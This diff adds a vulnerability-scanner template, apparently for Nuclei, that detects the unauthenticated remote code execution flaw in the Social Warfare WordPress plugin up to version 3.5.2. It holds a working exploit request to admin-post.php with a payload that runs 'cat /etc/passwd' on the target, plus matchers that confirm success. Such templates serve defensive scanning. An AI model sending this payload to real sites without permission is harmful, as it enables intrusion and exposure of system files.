@@ -1,0 +1,44 @@
+id: wp-social-warfare-rce
+name: Social Warfare <= 3.5.2 - Remote Code Execution
+author: theamanrawat
+severity: critical
+description: Unauthenticated remote code execution has been discovered in functionality that handles settings import.
+tags:
+- wordpress
+- wpscan
+- wp-plugin
+- wp
+- social-warfare
+- rce
+- vuln
+- nuclei
+references:
+- https://wpscan.com/vulnerability/9259
+- https://wordpress.org/plugins/social-warfare/
+info:
+  remediation: Fixed in version 3.5.3
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /wp-admin/admin-post.php?swp_debug=load_options&swp_url={{path}} HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  attack: batteringram
+  payloads:
+    path:
+    - <pre>system('cat /etc/passwd')</pre>
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: word
+    words:
+    - No changes made
+  - type: status
+    status:
+    - 500
